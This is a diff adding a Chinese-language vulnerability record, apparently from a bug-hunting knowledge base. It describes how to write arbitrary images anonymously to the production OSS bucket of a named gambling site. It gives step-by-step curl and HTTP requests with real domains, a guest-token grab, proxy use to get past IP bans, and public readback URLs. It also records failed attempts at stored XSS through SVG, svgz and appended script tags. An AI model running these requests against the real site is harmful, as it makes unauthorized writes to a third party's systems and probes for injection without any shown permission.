@@ -1,0 +1,76 @@
+# 前置
+- 目标为 WG-lobby / hall 系博彩大厅，业务后端 www.qitian.me，前端域名 qtyl001.com（同时作 Domain 头），siteCode=1169。
+- 无需账号 / Cookie / 注册。游客 staticToken 由 getSysInfo 匿名下发，也硬编码在前端 bundle（/assets/theme-0/chunk-closure-startup*.js 的 staticToken）。
+- 执行机需走平台出口代理（目标对直连 IP 有封禁/SSL 异常）；有 HTTP 代理时 curl 用 -x <PROXY>，python 用 requests(trust_env=False)。
+
+# 步骤 1：匿名取游客 token
+curl -sS -x <PROXY> \
+  'https://www.qitian.me/hall/api/gohal/getSysInfo?siteCode=1169&currency=USDT&language=en&platformType=5&osType=4' \
+  -H 'sitecode: 1169' -H 'domain: qitian.me'
+=> 200 {"code":1,"msg":"返回成功","data":{"token":"<GUEST_STATIC_TOKEN>", ...}}
+判据：全程无 Cookie / 无 Authorization 仍返回 token。
+
+# 步骤 2：匿名 multipart 上传（写入生产 OSS 公开桶）
+POST /hall/api/backstage/upload?currency=USDT&language=en&platformType=5&osType=4&siteCode=1169 HTTP/2
+Host: www.qitian.me
+Token: <GUEST_STATIC_TOKEN>
+Device: 811878db-74e9-46f7-b42e-4288d17eabc9      # 任意 UUID v4，服务端不校验真实性
+Sitecode: 1169
+X-Device: 1-1
+Domain: qtyl001.com
+Upload-Business-Id: publicityPlaza                 # claim 等其它业务同样可用
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="uploadfile"; filename="real.png"
+Content-Type: image/png
+
+<真实可解码 1x1 PNG，70 字节>
+------X--
+
+=> 200 {"code":1,"msg":"返回成功","time":1794434665,
+        "data":{"url":"{$WG_BUCKET_SITE$}/publicityplaza/upload/493558327_20261112060425.213.png?"}}
+
+说明：{$WG_BUCKET_SITE$} 是站点侧模板占位，回读时替换为前端域名或桶自定义域。
+服务端对内容做真实图片解码 + 重编码（输出带 pHYs 的合法 PNG，丢弃尾部附加数据），
+扩展名也走白名单；落地 Content-Type 固定 image/png。
+
+# 步骤 3：匿名回读（同 key 三宿主一致）
+GET https://qtyl001.com/publicityplaza/upload/493558327_20261112060425.213.png
+GET https://web-al-oss-1169.scf777.net/publicityplaza/upload/493558327_20261112060425.213.png
+GET https://nllj2m-1169-ppp.oss-accelerate.aliyuncs.com/publicityplaza/upload/493558327_20261112060425.213.png
+=> 三条均 200，Content-Type: image/png，Content-Length: 91，
+   md5 651ad07797152111078e4c7707475b6e，X-Oss-Request-Id: 6AF4E66F3F9B8730396C847E
+
+注意：服务端重编码后 md5 通常与上传件不同，一致性要以「三宿主之间」比对为准。
+
+# 步骤 4：边界判定（定级依据）
+GET https://qtyl001.com/publicityplaza/upload/493558327_20261112060425.213.png?response-content-type=text/html
+=> 400 application/xml
+   <Error><Code>InvalidRequest</Code>
+   <Message>Can not override response header for an anonymous user</Message>
+   <EC>0017-00000901</EC></Error>
+=> 匿名者不能把对象 MIME 改成 text/html，不能托管可渲染页面。
+
+真 PNG 尾部拼 <script> 上传 => 403 forbidden（WAF 拦截）。
+
+# 对照与常见失败
+- 缺 URL query（currency/language/platformType/osType/siteCode）
+  => 200 {"err_code":410099,"msg":"The current device has been logged out..."}；补齐即成功。
+- 随机 UUID 当 Token => 同样 410099（服务端确实校验这枚游客 staticToken）。
+- 不带 Upload-Business-Id => 「您的请求无效」，带上却是 405 MethodNotAllowed（请求被转去 OSS）；PUT 变 403。必须带业务头走网关 multipart POST。
+- PNG 魔数 + 文本 / gzip-SVG(.svgz) / 明文 SVG / 真 PNG 改名 .svgz / .svg
+  => 全部 416 {"code":416,"errorCode":4112416,"msg":"The file format or file size you uploaded does not comply with"}
+- 内容含 <script> => 403 forbidden（WAF）。
+- 上传成功但浏览器打开即下载：MIME 恒 image/png，扩展名白名单，不能靠 svgz/SVG 渲染。
+
+# 与旧记录的关系（重要修正）
+- 同站点旧条目 #1235 记的「.svgz + 8 字节 PNG 魔数 + 任意字节可过、落地 binary/octet-stream」在当前版本已失效：
+  现在只收真实可解码图片，落地 image/png。按本条执行。
+- 「.svgz + gzip-SVG 包 iframe」路线已在负面条目 #812 证否。
+- 另一写入面 /hall/api/finance/upload/presigned/urls 是 OSS 预签名 PUT、落私桶、只写不可读，与本条目的公开可读桶不是同一个面。
+
+# 影响
+未认证者可向站点生产存储投放任意图片，消耗存储/流量，并以官方域名及 OSS 桶域公开托管；
+因内容被强制重编码为图片、MIME 匿名不可改写，无法承载 HTML/iframe/存储型 XSS，
+故定级 low（未预期写入 + 公开托管）。
